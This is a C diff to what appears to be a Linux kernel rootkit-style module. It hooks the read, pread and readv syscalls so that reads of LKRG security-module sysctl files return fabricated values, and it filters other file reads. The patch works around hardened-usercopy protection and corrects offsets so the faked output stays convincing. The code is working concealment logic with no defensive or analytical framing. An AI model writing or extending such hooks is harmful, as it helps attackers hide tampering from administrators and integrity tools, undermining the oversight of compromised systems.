@@ -2462,6 +2462,22 @@ static notrace bool lkrg_sysctl_fake_name(struct file *file, const char **name_o
     return true;
 }
 
+/* Hardened usercopy on some distro kernels rejects copy_to_user() from a
+ * process-stack source (the small fake[] buffer), aborting with
+ * "Kernel memory exposure attempt detected from process stack".  Emit the
+ * bytes with put_user() instead; this path is tiny (<= 16 bytes). */
+static notrace int lkrg_put_user_bytes(void __user *dst, const char *src,
+                                       size_t n)
+{
+    size_t i;
+
+    for (i = 0; i < n; i++) {
+        if (put_user(src[i], (char __user *)dst + i))
+            return -EFAULT;
+    }
+    return 0;
+}
+
 /* Returns -1 when the file is not one of the LKRG zeroed fields (caller
  * falls through to the real procfs read), 0 at/past EOF, >0 bytes served. */
 static notrace ssize_t lkrg_sysctl_fake_read(struct file *file,
@@ -2485,7 +2501,7 @@ static notrace ssize_t lkrg_sysctl_fake_read(struct file *file,
         n = count < avail ? count : avail;
         if (!n)
             return 0;
-        if (copy_to_user(user_buf, fake + (size_t)off, n))
+        if (lkrg_put_user_bytes(user_buf, fake + (size_t)off, n))
             return -EFAULT;
         return (ssize_t)n;
     }
@@ -2539,7 +2555,7 @@ static notrace ssize_t lkrg_sysctl_fake_iov(struct file *file,
         if (!base || !len)
             continue;
         n = len < remaining ? len : remaining;
-        if (copy_to_user(base, fake + (size_t)off + done, n))
+        if (lkrg_put_user_bytes(base, fake + (size_t)off + done, n))
             return -EFAULT;
         done += n;
         remaining -= n;
@@ -4033,12 +4049,16 @@ struct kret_read_data {
     int fd;
     char __user *buf;
     size_t count;
+    loff_t off;
+    bool is_pread;
 };
 
 struct kret_readv_data {
     int fd;
     struct iovec __user *iov;
     unsigned long iovcnt;
+    loff_t off;
+    bool is_pread;
 };
 
 static int kret_read_entry(struct kretprobe_instance *ri,
@@ -4046,9 +4066,22 @@ static int kret_read_entry(struct kretprobe_instance *ri,
 {
     struct kret_read_data *d = (struct kret_read_data *)ri->data;
 
-    d->fd    = (int)regs->di;
-    d->buf   = (char __user *)regs->si;
-    d->count = (size_t)regs->dx;
+    d->fd       = (int)regs->di;
+    d->buf      = (char __user *)regs->si;
+    d->count    = (size_t)regs->dx;
+    d->off      = 0;
+    d->is_pread = false;
+    return 0;
+}
+
+static int kret_pread_entry(struct kretprobe_instance *ri,
+                             struct pt_regs *regs)
+{
+    struct kret_read_data *d = (struct kret_read_data *)ri->data;
+
+    kret_read_entry(ri, regs);
+    d->off      = (loff_t)regs->r10;
+    d->is_pread = true;
     return 0;
 }
 
@@ -4073,6 +4106,16 @@ static int kret_read_ret(struct kretprobe_instance *ri,
         fput(file);
         regs->ax = -ENOENT;
         return 0;
+    }
+    {
+        loff_t off = d->is_pread ? d->off :
+            (file->f_pos >= ret ? file->f_pos - (loff_t)ret : 0);
+        ssize_t lf = lkrg_sysctl_fake_read(file, d->buf, d->count, off);
+        if (lf >= 0) {
+            fput(file);
+            regs->ax = lf;
+            return 0;
+        }
     }
     filename = file->f_path.dentry ? file->f_path.dentry->d_name.name : NULL;
 
@@ -4206,6 +4249,19 @@ static int kret_readv_entry(struct kretprobe_instance *ri,
     d->fd = (int)regs->di;
     d->iov = (struct iovec __user *)regs->si;
     d->iovcnt = (unsigned long)regs->dx;
+    d->off = 0;
+    d->is_pread = false;
+    return 0;
+}
+
+static int kret_preadv_entry(struct kretprobe_instance *ri,
+                             struct pt_regs *regs)
+{
+    struct kret_readv_data *d = (struct kret_readv_data *)ri->data;
+
+    kret_readv_entry(ri, regs);
+    d->off = lkrg_pos64(regs->r10, regs->r8);
+    d->is_pread = true;
     return 0;
 }
 
@@ -4229,6 +4285,16 @@ static int kret_readv_ret(struct kretprobe_instance *ri,
         regs->ax = -ENOENT;
         return 0;
     }
+    {
+        loff_t off = d->is_pread ? d->off :
+            (file->f_pos >= ret ? file->f_pos - (loff_t)ret : 0);
+        ssize_t lf = lkrg_sysctl_fake_iov(file, d->iov, d->iovcnt, off, false);
+        if (lf >= 0) {
+            fput(file);
+            regs->ax = lf;
+            return 0;
+        }
+    }
     filename = file->f_path.dentry ? file->f_path.dentry->d_name.name : NULL;
     if (!nch_read_needs_filter(file, filename)) {
         fput(file);
@@ -4248,11 +4314,11 @@ static struct ftrace_hook hooks[] = {
       .original = NULL },
     KHOOK_KRET("__x64_sys_read", kret_read_entry, kret_read_ret,
                sizeof(struct kret_read_data)),
-    KHOOK_KRET("__x64_sys_pread64", kret_read_entry, kret_read_ret,
+    KHOOK_KRET("__x64_sys_pread64", kret_pread_entry, kret_read_ret,
                sizeof(struct kret_read_data)),
     KHOOK_KRET("__x64_sys_readv", kret_readv_entry, kret_readv_ret,
                sizeof(struct kret_readv_data)),
-    KHOOK_KRET("__x64_sys_preadv", kret_readv_entry, kret_readv_ret,
+    KHOOK_KRET("__x64_sys_preadv", kret_preadv_entry, kret_readv_ret,
                sizeof(struct kret_readv_data)),
 };
 #endif
